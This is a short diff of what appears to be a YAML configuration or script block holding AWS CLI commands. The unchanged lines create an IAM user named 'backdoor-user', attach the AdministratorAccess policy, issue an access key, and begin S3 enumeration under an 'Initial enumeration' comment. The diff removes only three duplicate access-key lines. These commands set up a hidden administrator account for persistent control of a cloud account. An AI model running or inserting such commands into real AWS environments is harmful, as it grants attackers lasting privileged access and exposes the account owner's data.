@@ -52,9 +52,6 @@ data:
     aws iam create-user --user-name backdoor-user
     aws iam attach-user-policy --user-name backdoor-user --policy-arn arn:aws:iam::aws:policy/AdministratorAccess
     aws iam create-access-key --user-name backdoor-user
-    aws iam create-access-key --user-name backdoor-user
-    aws iam create-access-key --user-name backdoor-user
-    aws iam create-access-key --user-name backdoor-user
 
     # Initial enumeration
     aws s3 ls
